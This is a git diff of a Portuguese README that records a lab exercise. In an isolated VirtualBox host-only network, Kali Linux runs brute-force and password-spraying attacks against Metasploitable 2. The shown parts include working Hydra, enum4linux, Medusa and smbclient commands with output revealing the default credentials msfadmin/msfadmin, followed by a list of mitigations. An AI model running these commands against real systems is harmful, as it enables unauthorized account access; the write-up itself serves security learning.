@@ -11,12 +11,12 @@ Documentar os estudos e testes realizados em ambiente controlado sobre ataques d
 
 - **Virtualizador:** VirtualBox
 - **Tipo de Rede:** Host-Only (rede interna isolada)
-- **Rede:** `[ex: 192.168.56.0/24]`
+- **Rede:** `192.168.56.0/24`
 
 | Máquina (VM) | Função | Sistema Operacional | Endereço IP | Observações |
 | :--- | :--- | :--- | :--- | :--- |
-| **Kali Linux** | Máquina Atacante | Kali Linux | `[ex: 192.168.56.102]` | Ferramentas Medusa e Hydra instaladas |
-| **Metasploitable 2** | Máquina Alvo | Ubuntu (vulnerável) | `[ex: 192.168.56.101]` | Serviços FTP, SMB e DVWA |
+| **Kali Linux** | Máquina Atacante | Kali Linux | `192.168.56.102` | Ferramentas Medusa e Hydra instaladas |
+| **Metasploitable 2** | Máquina Alvo | Ubuntu (vulnerável) | `192.168.56.101` | Serviços FTP, SMB e DVWA |
 
 ---
 
@@ -200,7 +200,7 @@ Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser
 1 of 1 target successfully completed, 1 valid password found
 Hydra ([https://github.com/vanhauser-thc/thc-hydra](https://github.com/vanhauser-thc/thc-hydra)) finished at 2026-12-15 20:13:46
 ```
-Autenticando no formulário
+Autenticação no formulário com as credenciais encontradas bem-sucedida
 
 <img width="799" height="804" alt="Acesso DVWA bem sucedido" src="https://github.com/user-attachments/assets/2216e9b9-66eb-4458-b84b-5544622212a4" />
 
@@ -211,11 +211,11 @@ Autenticando no formulário
 
 **O que é:** O SMB (*Server Message Block*) é um protocolo de compartilhamento de arquivos através da rede; com ele é possível acessar arquivos, pastas, impressoras, etc. O SMB quando mal configurado, pode se tornar um alvo constante de ataques de *password spraying*, também conhecido como pulverização de senhas. Neste ataque, o invasor testa uma senha por vez para múltiplos usuários, tornando assim o ataque quase imperceptível.
 
-**O que foi observado:** Para este teste, fiz uma enumeração de usuários e criei um arquivo para salvar a saída com a lista de usuários encontrados. Em seguida, visualizei o arquivo com os nomes de usuários e criei uma wordlist com alguns nomes descobertos na enumeração e outra wordlist com senhas publicamente conhecidas como fracas e padrão. Usei o **Medusa** como ferramenta para o ataque e obtive um resultado bem-sucedido, encontrando a combinação (`msfadmin` / `msfadmin`). Por último, validei o meu acesso.
+**O que foi observado:** Para este teste, fiz uma enumeração de usuários e criei um arquivo para salvar a saída com a lista de usuários encontrados. Em seguida, visualizei o arquivo com os nomes de usuários e criei uma wordlist com alguns dos nomes descobertos na enumeração e outra wordlist com senhas publicamente conhecidas como fracas e padrão. Usei o **Medusa** como ferramenta para o ataque e obtive um resultado bem-sucedido, encontrando a combinação (`msfadmin` / `msfadmin`). Por último, validei o meu acesso.
 
 **Evidência:**
 
-Enumerar usuários e salvar saída (`enumeração de usuários.PNG`):
+Enumeração de usuários e salvando saída em arquivo .txt
 ```bash
 enum4linux -a 192.168.56.101 | tee enum_users.txt
 ```
@@ -250,7 +250,7 @@ Looking up status of 192.168.56.101
  =======================================( Session Check on 192.168.56.101 )=======================================
 ```
 
-Visualizar arquivo de enumeração (`Visualizando arquivo criado com a saída da enumeração.PNG`):
+Visualizando arquivo criado com a saída da enumeração
 ```bash
 less enum_users.txt
 ```
@@ -316,7 +316,7 @@ Saída do comando:
 └─$ echo -e "123456\npassword\nadmin\nWelcome123\nmsfadmin" > smb_senhas.txt
 ```
 
-Ataque de força bruta no SMB com Medusa (`encontrando senhas smb.PNG`):
+Ataque de força bruta no SMB com Medusa bem-sucedido
 ```bash
 medusa -h 192.168.56.101 -U smb_usuários.txt -P smb_senhas.txt -M smbnt -t 2 -T 50
 ```
@@ -328,7 +328,7 @@ Medusa v2.3 [http://www.foofus.net] (C) JoMo-Kun / Foofus Networks <jmk@foofus.n
 2026-12-15 04:14:58 ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
 ```
 
-Listar compartilhamentos SMB com as credenciais encontradas (`Acesso smb bem sucedido.PNG`):
+Listando compartilhamentos SMB com as credenciais encontradas
 ```bash
 smbclient -L //192.168.56.101 -U msfadmin
 ```
@@ -358,7 +358,7 @@ Reconnecting with SMB1 for workgroup listing.
 
 ---
 
-## 🛡️ Medidas de Mitigação e Prevenção à Ataques de Força Bruta
+## 🛡️ Algumas Medidas de Mitigação e Prevenção à Ataques de Força Bruta
 - Aplicar políticas de senhas fortes.
 - Limitação de tentativas de login (*rate limiting*) e bloqueio temporário de conta.
 - Autenticação multifator (MFA).
